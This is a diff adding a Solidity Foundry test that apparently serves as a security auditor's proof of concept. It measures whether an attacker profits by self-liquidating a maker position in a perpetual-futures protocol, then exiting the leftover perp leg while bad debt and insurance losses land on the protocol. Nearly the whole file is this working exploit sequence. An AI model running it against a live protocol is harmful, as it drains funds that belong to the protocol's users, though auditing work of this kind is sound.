@@ -1,0 +1,202 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+
+/// Economic calibration of the "full maker liquidation writes off the USD leg and returns the
+/// perp leg free" claim. Measures the attacker's NET USDC in/out end to end.
+contract MakerFullLiqEcon is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+
+    address public immutable ATTACKER = makeAddr("ATTACKER");
+    address public immutable HELPER = makeAddr("HELPER");
+
+    // deep maker straddling spot: supplies depth + long capacity
+    int24 public constant H_LOWER = 30000;
+    int24 public constant H_UPPER = 48000;
+    uint128 public constant H_LIQ = 2e9;
+    uint128 public constant H_MARGIN = 20000e6;
+
+    uint256 public helperId;
+    uint256 public attackerId;
+    uint256 public shorterN;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        deal(USDC, HELPER, H_MARGIN);
+        vm.startPrank(HELPER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        helperId = perp.openMaker(
+            OpenMakerParams({
+                holder: HELPER,
+                margin: H_MARGIN,
+                tickLower: H_LOWER,
+                tickUpper: H_UPPER,
+                liquidity: H_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    function _amm() internal view returns (uint256) {
+        (,, uint256 ammPrice,) = perp.poolState();
+        return ammPrice * 1e6 / Q96; // price scaled 1e6
+    }
+
+    /// third party sells `perps` (negative) into the book, pushing price down
+    function _push(int256 perps) internal {
+        address s2 = address(uint160(0xBEEF0000 + shorterN++));
+        uint128 m = uint128(uint256(-perps)) * 60 / 1e6 * 1e6 / 2; // 50% of notional, plenty
+        if (m < 5e6) m = 5e6;
+        deal(USDC, s2, m);
+        vm.startPrank(s2);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        perp.openTaker(OpenTakerParams({holder: s2, margin: m, perpDelta: perps, amt1Limit: MIN_AMT1_OUT}));
+        vm.stopPrank();
+    }
+
+    /// max margin the attacker can pull out right now (binary search against the 0.9 gate)
+    function _maxWithdraw() internal returns (uint128 best) {
+        uint128 lo = 0;
+        uint128 hi = position(perp, attackerId).margin;
+        for (uint256 i = 0; i < 40; i++) {
+            uint128 mid = (lo + hi) / 2;
+            if (mid == lo) break;
+            uint256 snap = vm.snapshotState();
+            vm.prank(ATTACKER);
+            (bool ok,) = address(perp).call(
+                abi.encodeCall(
+                    perp.adjustMaker,
+                    (
+                        AdjustMakerParams({
+                            posId: attackerId,
+                            marginDelta: -int128(mid),
+                            liquidityDelta: 0,
+                            amt0Limit: 0,
+                            amt1Limit: 0
+                        })
+                    )
+                )
+            );
+            vm.revertToState(snap);
+            if (ok) {
+                lo = mid;
+                best = mid;
+            } else {
+                hi = mid;
+            }
+        }
+    }
+
+    function _runAttack(int24 aLower, int24 aUpper, uint128 aLiq, int256 crossSize, int256 nudge, string memory tag)
+        internal
+        returns (int256 profit)
+    {
+        console2.log("=================", tag);
+        deal(USDC, ATTACKER, 100000e6);
+        uint256 balBefore = USDC.balanceOf(ATTACKER);
+
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        attackerId = perp.openMaker(
+            OpenMakerParams({
+                holder: ATTACKER,
+                margin: 50000e6, // generous; excess is withdrawn back below
+                tickLower: aLower,
+                tickUpper: aUpper,
+                liquidity: aLiq,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+
+        Position memory p0 = position(perp, attackerId);
+        uint256 U = uint256(uint128(-p0.delta.amount1()));
+        console2.log("  U (usd leg notional)", U);
+        console2.log("  amm before cross    ", _amm());
+
+        // price crosses the attacker range downward (third party flow)
+        _push(crossSize);
+        console2.log("  amm after cross     ", _amm());
+
+        // pull margin to the 0.9 gate, atomically at attack time
+        uint128 w = _maxWithdraw();
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: attackerId, marginDelta: -int128(w), liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        console2.log("  margin left         ", position(perp, attackerId).margin);
+        console2.log("  net capital at risk ", balBefore - USDC.balanceOf(ATTACKER));
+
+        // nudge below the threshold
+        if (nudge != 0) _push(nudge);
+
+        uint128 L = makerDetails(perp, attackerId).liquidity;
+        uint128 bdBefore = perp.solvencyState().badDebt;
+        uint80 insBefore = perp.feeFund().insurance;
+        vm.prank(ATTACKER);
+        try perp.liquidateMaker(attackerId, ATTACKER, L) {}
+        catch {
+            console2.log("  LIQUIDATION REVERTED (not liquidatable)");
+            return type(int256).min;
+        }
+        Position memory z = position(perp, attackerId);
+        console2.log("  zombie perp leg     ", uint256(uint128(z.delta.amount0())));
+        console2.log("  zombie usd leg (0?) ", z.delta.amount1());
+        console2.log("  zombie margin       ", z.margin);
+        console2.log("  badDebt minted      ", perp.solvencyState().badDebt - bdBefore);
+        console2.log("  insurance burned    ", insBefore - perp.feeFund().insurance);
+
+        if (z.delta.amount0() != 0) {
+            vm.prank(ATTACKER);
+            try perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: attackerId,
+                    marginDelta: 0,
+                    perpDelta: -int256(int128(z.delta.amount0())),
+                    amt1Limit: 0
+                })
+            ) {} catch {
+                console2.log("  ZOMBIE EXIT REVERTED");
+                return type(int256).min;
+            }
+        }
+        uint256 balAfter = USDC.balanceOf(ATTACKER);
+        profit = int256(balAfter) - int256(balBefore);
+        console2.log("  amm after exit      ", _amm());
+        if (profit >= 0) console2.log("  >>> PROFIT (usdc)   ", uint256(profit));
+        else console2.log("  >>> LOSS (usdc)     ", uint256(-profit));
+        console2.log("  profit bps of U     ", profit * 10000 / int256(U));
+    }
+
+    // narrow range (~1% wide: 39000..39090 is 9 ticks*... use tick spacing 30)
+    function test_narrowRange_justBelow() public {
+        _runAttack(39000, 39090, 1.4e9, -1e6, -0.05e6, "narrow range, small cross");
+    }
+
+    function test_narrowRange_biggerCross() public {
+        _runAttack(39000, 39090, 1.4e9, -3e6, -0.2e6, "narrow range, bigger cross");
+    }
+
+    function test_widerRange() public {
+        _runAttack(38700, 39540, 1.4e9, -6e6, -1e6, "wider range");
+    }
+
+    function test_narrow_noNudge() public {
+        _runAttack(39000, 39090, 1.4e9, -2e6, 0, "narrow, no nudge");
+    }
+}
